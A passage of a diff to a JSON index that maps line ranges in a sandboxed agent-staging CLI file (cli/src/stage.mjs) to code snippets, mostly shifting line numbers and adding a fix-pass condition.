    "file": "cli/src/stage.mjs",
    "start": "const repository = openRepository({ runner, cwd });",
-   "end": "if (definition.WRITES_BUNDLE) seed = await seedPack(copy);"
+   "end": "if (definition.WRITES_BUNDLE || fixPass) seed = await seedPack(copy);"
   },
-  "cli/src/stage.mjs:559-568": {
+  "cli/src/stage.mjs:581-590": {
    "file": "cli/src/stage.mjs",
    "start": "/** Why a run with a GitHub token in `env` is refused, or null. */",
    "end": "}"
   },
-  "cli/src/stage.mjs:649-675": {
+  "cli/src/stage.mjs:671-697": {
    "file": "cli/src/stage.mjs",
    "start": "async ({ driver, clocks }) => {",
    "end": ");"
   },
-  "cli/src/stage.mjs:678-686": {
+  "cli/src/stage.mjs:700-708": {
    "file": "cli/src/stage.mjs",
    "start": "/**",
    "end": "*/"
   },
-  "cli/src/stage.mjs:738-744": {
+  "cli/src/stage.mjs:760-766": {
    "file": "cli/src/stage.mjs",
    "start": "out(`Sandbox: starting ${driver.container}.`);",
    "end": ");"
   },
-  "cli/src/stage.mjs:738-745": {
+  "cli/src/stage.mjs:760-767": {
    "file": "cli/src/stage.mjs",
    "start": "out(`Sandbox: starting ${driver.container}.`);",
    "end": "if (seed) await seedRepository({ driver, definition, commit, seed, sandbox, out });"
   },
-  "cli/src/stage.mjs:738-762": {
+  "cli/src/stage.mjs:760-784": {
    "file": "cli/src/stage.mjs",
    "start": "out(`Sandbox: starting ${driver.container}.`);",
    "end": "await driver.renew();"
   },
-  "cli/src/stage.mjs:745": {
+  "cli/src/stage.mjs:767": {
    "file": "cli/src/stage.mjs",
    "start": "if (seed) await seedRepository({ driver, definition, commit, seed, sandbox, out });"
   },
-  "cli/src/stage.mjs:746-750": {
+  "cli/src/stage.mjs:768-772": {
    "file": "cli/src/stage.mjs",
    "start": "if (sandbox.setup === null) {",
    "end": "}"
   },
-  "cli/src/stage.mjs:751-752": {
+  "cli/src/stage.mjs:773-774": {
    "file": "cli/src/stage.mjs",
    "start": "const egress = await driver.openSetupEgress(steps.registries);",
    "end": "out(`Setup: running setup_commands in a setup container of their own; ${egress.note}.`);"
   },
-  "cli/src/stage.mjs:753-759": {
+  "cli/src/stage.mjs:775-781": {
    "file": "cli/src/stage.mjs",
    "start": "await runCommands({",
    "end": "});"
   },
-  "cli/src/stage.mjs:757": {
+  "cli/src/stage.mjs:779": {
    "file": "cli/src/stage.mjs",
    "start": "env: [...egress.env, \"CI=true\"],"
   },
-  "cli/src/stage.mjs:761": {
+  "cli/src/stage.mjs:783": {
    "file": "cli/src/stage.mjs",
    "start": "await cut();"
   },
-  "cli/src/stage.mjs:762": {
+  "cli/src/stage.mjs:784": {
    "file": "cli/src/stage.mjs",
    "start": "await driver.renew();"
   },
-  "cli/src/stage.mjs:762-773": {
+  "cli/src/stage.mjs:784-795": {
    "file": "cli/src/stage.mjs",
    "start": "await driver.renew();",
    "end": "if (installAgent) await driver.installAgent(out);"
   },
-  "cli/src/stage.mjs:763-765": {
+  "cli/src/stage.mjs:785-787": {
    "file": "cli/src/stage.mjs",
    "start": "out(",
    "end": ");"
   },
-  "cli/src/stage.mjs:766": {
+  "cli/src/stage.mjs:788": {
    "file": "cli/src/stage.mjs",
    "start": "await driver.copyIn(carried, \"carrying setup's files over\");"
   },
-  "cli/src/stage.mjs:766-772": {
+  "cli/src/stage.mjs:788-794": {
    "file": "cli/src/stage.mjs",
    "start": "await driver.copyIn(carried, \"carrying setup's files over\");",
    "end": "if (seed) await seedRepository({ driver, definition, commit, seed, sandbox, out });"
   },
-  "cli/src/stage.mjs:767": {
+  "cli/src/stage.mjs:789": {
    "file": "cli/src/stage.mjs",
    "start": "await restoreCheckout({ driver, shape, workspace, root: definition.WORKSPACE });"
   },
-  "cli/src/stage.mjs:767-771": {
+  "cli/src/stage.mjs:789-793": {
    "file": "cli/src/stage.mjs",
    "start": "await restoreCheckout({ driver, shape, workspace, root: definition.WORKSPACE });",
    "end": ");"
   },
-  "cli/src/stage.mjs:772": {
+  "cli/src/stage.mjs:794": {
    "file": "cli/src/stage.mjs",
    "start": "if (seed) await seedRepository({ driver, definition, commit, seed, sandbox, out });"
   },
-  "cli/src/stage.mjs:825-872": {
+  "cli/src/stage.mjs:849-897": {
    "file": "cli/src/stage.mjs",
    "start": "await buildSandbox({",
    "end": ");"
   },
-  "cli/src/stage.mjs:839-858": {
+  "cli/src/stage.mjs:864-883": {
    "file": "cli/src/stage.mjs",
    "start": "const hosts = egressHosts(shape);",
    "end": ");"
   },
-  "cli/src/stage.mjs:860-872": {
+  "cli/src/stage.mjs:885-897": {
    "file": "cli/src/stage.mjs",
    "start": "const names = inputs.map((input) => input.name);",
    "end": ");"
   },
-  "cli/src/stage.mjs:869": {
+  "cli/src/stage.mjs:894": {
    "file": "cli/src/stage.mjs",
    "start": "...inputs.map(({ name, data }) => ({ path: `${definition.IN_DIR.slice(1)}/${name}`, data })),"
   },
-  "cli/src/stage.mjs:873-908": {
+  "cli/src/stage.mjs:898-937": {
    "file": "cli/src/stage.mjs",
-   "start": "const plan = adapterFor(harness)({",
+   "start": "const planFor = (briefPath) =>",
    "end": ");"
   },
-  "cli/src/stage.mjs:919-925": {
+  "cli/src/stage.mjs:964-970": {
    "file": "cli/src/stage.mjs",
    "start": "// The Stage is over: no route out is left open while anything comes out.",
    "end": ");"
-  },
-  "cli/src/stage.mjs:982-1004": {
-   "file": "cli/src/stage.mjs",
-   "start": "const file = await driver.copyOut(definition.RESULT_PATH, {",
-   "end": "}"
-  },
-  "cli/src/stage.mjs:982-1030": {
-   "file": "cli/src/stage.mjs",
-   "start": "const file = await driver.copyOut(definition.RESULT_PATH, {",
-   "end": "if (stopped) return STOPPED_EXIT;"
   },
   "cli/src/stage/implement.mjs:103-120": {
    "file": "cli/src/stage/implement.mjs",
